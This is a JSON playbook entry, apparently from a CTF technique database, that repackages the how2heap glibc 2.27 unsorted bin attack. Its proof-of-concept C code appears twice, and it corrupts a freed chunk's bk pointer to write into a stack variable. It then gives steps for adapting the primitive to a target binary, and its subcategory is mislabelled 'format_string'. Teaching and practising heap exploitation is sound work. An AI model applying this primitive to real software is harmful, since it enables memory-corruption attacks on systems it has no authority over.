@@ -1,0 +1,184 @@
+{
+  "id": "pwn-tech-how2heap-663b6de9489c",
+  "technique_id": "TECH-8B1D3EBA9A1EFE48",
+  "name": "Unsorted Bin Attack — how2heap glibc 2.27",
+  "category": "pwn",
+  "schema_category": "pwn",
+  "subcategory": "format_string",
+  "platform": "how2heap glibc 2.27",
+  "difficulty": "hard",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "glibc malloc",
+    "tcache",
+    "fastbin",
+    "unsorted bin",
+    "large bin"
+  ],
+  "description": "how2heap demonstration of Unsorted Bin Attack — how2heap glibc 2.27.",
+  "concept": "Understand and adapt the Unsorted Bin Attack — how2heap glibc 2.27 allocator technique.",
+  "objective": "Understand and adapt the Unsorted Bin Attack — how2heap glibc 2.27 allocator technique.",
+  "prerequisites": [],
+  "indicators": [
+    "heap challenge",
+    "allocator metadata corruption",
+    "overlapping chunks",
+    "tcache/fastbin/unsorted bin manipulation"
+  ],
+  "flag_method": {},
+  "lessons_learned": [
+    "Technique: Unsorted Bin Attack — how2heap glibc 2.27.",
+    "The glibc version determines which checks and metadata layouts apply."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "shellphish/how2heap",
+    "url": "https://github.com/shellphish/how2heap/blob/0205b88e1da730f582de259f59638b10da4956e7/glibc_2.27/unsorted_bin_attack.c",
+    "author": "shellphish",
+    "license": "see repository",
+    "path": "glibc_2.27/unsorted_bin_attack.c",
+    "commit": "0205b88e1da730f582de259f59638b10da4956e7",
+    "source_urls": [
+      "https://github.com/shellphish/how2heap/blob/0205b88e1da730f582de259f59638b10da4956e7/glibc_2.27/unsorted_bin_attack.c"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/shellphish/how2heap/blob/0205b88e1da730f582de259f59638b10da4956e7/glibc_2.27/unsorted_bin_attack.c"
+  ],
+  "source_repository": "shellphish/how2heap",
+  "author": "shellphish",
+  "license": "see repository",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Converted from a how2heap C demonstration; the PoC was not executed.",
+    "evidence": "",
+    "updated_at": "2026-11-27T17:30:09.644440+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Converted from a how2heap C demonstration; the PoC was not executed.",
+  "when": {
+    "signals": [
+      "heap",
+      "allocator",
+      "how2heap",
+      "pwn"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "understand-primitive",
+      "phase": "analysis",
+      "title": "Understand the allocator primitive",
+      "action": "Read the demonstration and identify the corrupted allocator metadata.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "compile-demo",
+      "phase": "exploitation",
+      "title": "Compile and run the demonstration",
+      "action": "Compile against the matching glibc and run the PoC. Observe the chunk states and the resulting overlap/arbitrary write.",
+      "purpose": "",
+      "precondition": "",
+      "command": "gcc -g -o demo unsorted_bin_attack.c && ./demo",
+      "code": "#include <stdio.h>\n#include <stdlib.h>\n#include <assert.h>\n\nint main(){\n\tfprintf(stderr, \"This technique only works with buffers not going into tcache, either because the tcache-option for \"\n\t\t    \"glibc was disabled, or because the buffers are bigger than 0x408 bytes. See build_glibc.sh for build \"\n\t\t    \"instructions.\\n\");\n\tfprintf(stderr, \"This file demonstrates unsorted bin attack by write a large unsigned long value into stack\\n\");\n\tfprintf(stderr, \"In practice, unsorted bin attack is generally prepared for further attacks, such as rewriting the \"\n\t\t   \"global variable global_max_fast in libc for further fastbin attack\\n\\n\");\n\n\tvolatile unsigned long stack_var=0;\n\tfprintf(stderr, \"Let's first look at the target we want to rewrite on stack:\\n\");\n\tfprintf(stderr, \"%p: %ld\\n\\n\", &stack_var, stack_var);\n\n\tunsigned long *p=malloc(0x410);\n\tfprintf(stderr, \"Now, we allocate first normal chunk on the heap at: %p\\n\",p);\n\tfprintf(stderr, \"And allocate another normal chunk in order to avoid consolidating the top chunk with\"\n           \"the first one during the free()\\n\\n\");\n\tmalloc(500);\n\n\tfree(p);\n\tfprintf(stderr, \"We free the first chunk now and it will be inserted in the unsorted bin with its bk pointer \"\n\t\t   \"point to %p\\n\",(void*)p[1]);\n\n\t//------------VULNERABILITY-----------\n\n\tp[1]=(unsigned long)(&stack_var-2);\n\tfprintf(stderr, \"Now emulating a vulnerability that can overwrite the victim->bk pointer\\n\");\n\tfprintf(stderr, \"And we write it with the target address-16 (in 32-bits machine, it should be target address-8):%p\\n\\n\",(void*)p[1]);\n\n\t//------------------------------------\n\n\tmalloc(0x410);\n\tfprintf(stderr, \"Let's malloc again to get the chunk we just free. During this time, the target should have already been \"\n\t\t   \"rewritten:\\n\");\n\tfprintf(stderr, \"%p: %p\\n\", &stack_var, (void*)stack_var);\n\n\tassert(stack_var != 0);\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "The demo prints the corrupted state or the achieved overlap/write.",
+      "next_step": "",
+      "fallback": "Build with the matching glibc version and run under gdb/pwndbg.",
+      "risk": "low"
+    },
+    {
+      "id": "adapt-target",
+      "phase": "exploitation",
+      "title": "Adapt the primitive to the challenge",
+      "action": "Map the same allocator state to the target binary. Account for glibc version, tcache counts, safe-linking, and available leaks.",
+      "purpose": "",
+      "precondition": "",
+      "command": "gdb ./chall",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A controlled overlap, arbitrary write, or tcache poisoning in the target.",
+      "next_step": "",
+      "fallback": "Re-check the glibc version and allocator layout; adjust chunk sizes and ordering.",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "understand-primitive",
+      "phase": "analysis",
+      "title": "Understand the allocator primitive",
+      "action": "Read the demonstration and identify the corrupted allocator metadata.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "compile-demo",
+      "phase": "exploitation",
+      "title": "Compile and run the demonstration",
+      "action": "Compile against the matching glibc and run the PoC. Observe the chunk states and the resulting overlap/arbitrary write.",
+      "purpose": "",
+      "precondition": "",
+      "command": "gcc -g -o demo unsorted_bin_attack.c && ./demo",
+      "code": "#include <stdio.h>\n#include <stdlib.h>\n#include <assert.h>\n\nint main(){\n\tfprintf(stderr, \"This technique only works with buffers not going into tcache, either because the tcache-option for \"\n\t\t    \"glibc was disabled, or because the buffers are bigger than 0x408 bytes. See build_glibc.sh for build \"\n\t\t    \"instructions.\\n\");\n\tfprintf(stderr, \"This file demonstrates unsorted bin attack by write a large unsigned long value into stack\\n\");\n\tfprintf(stderr, \"In practice, unsorted bin attack is generally prepared for further attacks, such as rewriting the \"\n\t\t   \"global variable global_max_fast in libc for further fastbin attack\\n\\n\");\n\n\tvolatile unsigned long stack_var=0;\n\tfprintf(stderr, \"Let's first look at the target we want to rewrite on stack:\\n\");\n\tfprintf(stderr, \"%p: %ld\\n\\n\", &stack_var, stack_var);\n\n\tunsigned long *p=malloc(0x410);\n\tfprintf(stderr, \"Now, we allocate first normal chunk on the heap at: %p\\n\",p);\n\tfprintf(stderr, \"And allocate another normal chunk in order to avoid consolidating the top chunk with\"\n           \"the first one during the free()\\n\\n\");\n\tmalloc(500);\n\n\tfree(p);\n\tfprintf(stderr, \"We free the first chunk now and it will be inserted in the unsorted bin with its bk pointer \"\n\t\t   \"point to %p\\n\",(void*)p[1]);\n\n\t//------------VULNERABILITY-----------\n\n\tp[1]=(unsigned long)(&stack_var-2);\n\tfprintf(stderr, \"Now emulating a vulnerability that can overwrite the victim->bk pointer\\n\");\n\tfprintf(stderr, \"And we write it with the target address-16 (in 32-bits machine, it should be target address-8):%p\\n\\n\",(void*)p[1]);\n\n\t//------------------------------------\n\n\tmalloc(0x410);\n\tfprintf(stderr, \"Let's malloc again to get the chunk we just free. During this time, the target should have already been \"\n\t\t   \"rewritten:\\n\");\n\tfprintf(stderr, \"%p: %p\\n\", &stack_var, (void*)stack_var);\n\n\tassert(stack_var != 0);\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "The demo prints the corrupted state or the achieved overlap/write.",
+      "next_step": "",
+      "fallback": "Build with the matching glibc version and run under gdb/pwndbg.",
+      "risk": "low"
+    },
+    {
+      "id": "adapt-target",
+      "phase": "exploitation",
+      "title": "Adapt the primitive to the challenge",
+      "action": "Map the same allocator state to the target binary. Account for glibc version, tcache counts, safe-linking, and available leaks.",
+      "purpose": "",
+      "precondition": "",
+      "command": "gdb ./chall",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A controlled overlap, arbitrary write, or tcache poisoning in the target.",
+      "next_step": "",
+      "fallback": "Re-check the glibc version and allocator layout; adjust chunk sizes and ordering.",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "gdb",
+    "pwndbg",
+    "gef",
+    "pwntools",
+    "glibc"
+  ],
+  "playbook_type": "technique",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-27T17:30:09.644475+00:00",
+  "updated_at": "2026-11-27T17:38:46.385883+00:00"
+}
